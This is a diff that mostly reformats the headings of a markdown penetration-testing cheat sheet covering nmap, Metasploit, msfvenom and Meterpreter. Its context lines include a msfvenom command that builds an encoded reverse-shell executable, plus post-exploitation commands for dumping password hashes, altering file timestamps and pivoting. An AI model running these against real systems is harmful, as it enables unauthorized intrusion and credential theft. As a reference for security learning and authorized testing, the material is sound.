@@ -394,7 +394,8 @@ nmap 192.168.1.1 --packet-trace | Show the details of the packets that are sent 
 -O -max-os-tries	nmap 192.168.1.1 -O -max-os-tries 1	Set the maximum number x of OS detection tries against a target
 -A	nmap 192.168.1.1 -A	Enables OS detection, version detection, script scanning, and traceroute
 
-#### Metasploit Cheat Sheet
+
+### Metasploit Cheat Sheet
 
 <p align="center">
 <img src="/image/rapid7.png" height="100px" width="100px"><img src="/image/metasploit.png" height="100px" width="100px"><img src="/image/rapid7.png" height="100px" width="100px">
@@ -404,48 +405,48 @@ The Metasploit Project is a computer security project that provides information 
 
 Metasploit is a popular tool used by pentest experts. I have prepared a document for you to learn.
 
-#### Metasploit :
+### Metasploit :
 
-###### Search for module:
+##### Search for module:
 
 ```
 msf > search [regex]
 ```
 
-###### Specify and exploit to use:
+##### Specify and exploit to use:
 
 ```
 msf > use exploit/[ExploitPath]
 ```
 
-###### Specify a Payload to use:
+##### Specify a Payload to use:
 
 ```
 msf > set PAYLOAD [PayloadPath]
 ```
 
-###### Show options for the current modules:
+##### Show options for the current modules:
 
 ```
 msf > show options
 ```
 
-###### Set options:
+##### Set options:
 
 ```
 msf > set [Option] [Value]
 ```
 
-###### Start exploit:
+##### Start exploit:
 
 ```
 msf > exploit 
 ```
 
-##### Useful Auxiliary Modules
+#### Useful Auxiliary Modules
 
 
-###### Port Scanner:
+##### Port Scanner:
 
 ```
 msf > use auxiliary/scanner/portscan/tcp
@@ -453,7 +454,7 @@ msf > set RHOSTS 10.10.10.0/24
 msf > run
 ```
 
-###### DNS Enumeration:
+##### DNS Enumeration:
 
 ```
 msf > use auxiliary/gather/dns_enum
@@ -461,7 +462,7 @@ msf > set DOMAIN target.tgt
 msf > run
 ```
 
-###### FTP Server:
+##### FTP Server:
 
 ```
 msf > use auxiliary/server/ftp
@@ -469,14 +470,14 @@ msf > set FTPROOT /tmp/ftproot
 msf > run
 ```
 
-###### Proxy Server:
+##### Proxy Server:
 
 ```
 msf > use auxiliary/server/socks4
 msf > run 
 ```
 
-#### msfvenom :
+### msfvenom :
 
 The msfvenom tool can be used to generate Metasploit payloads (such as Meterpreter) as standalone files and optionally encode 
 them. This tool replaces the former msfpayload and msfencode tools. Run with ‘'-l payloads’ to get a list of payloads.
@@ -528,9 +529,9 @@ reverse_tcp -i 5 -e x86/shikata_ga_nai -f
 exe LHOST=10.1.1.1 LPORT=4444 > mal.exe
 ```
 
-##### Metasploit Meterpreter
+#### Metasploit Meterpreter
 
-###### Base Commands: 
+##### Base Commands: 
 
 ? / help: Display a summary of commands exit / quit: Exit the Meterpreter session
 
@@ -576,7 +577,7 @@ migrate: Jump to a given destination process ID
 
 - When inside a process, can access any files that process has a lock on.
 
-###### Network Commands:
+##### Network Commands:
 
 ipconfig: Show network interface information
 
@@ -584,7 +585,7 @@ portfwd: Forward packets through TCP session
 
 route: Manage/view the system's routing table
 
-###### Misc Commands:
+##### Misc Commands:
 
 idletime: Display the duration that the GUI of thetarget machine has been idle.
 
@@ -592,7 +593,7 @@ uictl [enable/disable] [keyboard/mouse]: Enable/disable either the mouse or keyb
 
 screenshot: Save as an image a screenshot of the target machine.
 
-###### Additional Modules:
+##### Additional Modules:
 
 use [module]: Load the specified module
 
@@ -604,9 +605,9 @@ hashdump: Dump the hashes from the box
 
 timestomp:Alter NTFS file timestamps
 
-##### Managing Sessions
+#### Managing Sessions
 
-###### Multiple Exploitation: 
+##### Multiple Exploitation: 
 
 Run the exploit expecting a single session that is immediately backgrounded:
 
@@ -620,33 +621,33 @@ Run the exploit in the background expecting one or more sessions that are immedi
 msf > exploit –j
 ```
 
-###### List all current jobs (usually exploit listeners):
+##### List all current jobs (usually exploit listeners):
 
 ```
 msf > jobs –l
 ```
 
-###### Kill a job:
+##### Kill a job:
 
 ```
 msf > jobs –k [JobID]
 ```
 
-##### Multiple Sessions:
+#### Multiple Sessions:
 
-###### List all backgrounded sessions:
+##### List all backgrounded sessions:
 
 ```
 msf > sessions -l
 ```
 
-###### Interact with a backgrounded session:
+##### Interact with a backgrounded session:
 
 ```
 msf > session -i [SessionID]
 ```
 
-###### Background the current interactive session:
+##### Background the current interactive session:
 
 ```
 meterpreter > <Ctrl+Z>
@@ -654,7 +655,7 @@ or
 meterpreter > background
 ```
 
-###### Routing Through Sessions:
+##### Routing Through Sessions:
 
 All modules (exploits/post/aux) against the target subnet mask will be pivoted through this session.
 
@@ -662,3 +663,4 @@ All modules (exploits/post/aux) against the target subnet mask will be pivoted t
 msf > route add [Subnet to Route To]
 [Subnet Netmask] [SessionID]
 ```
+
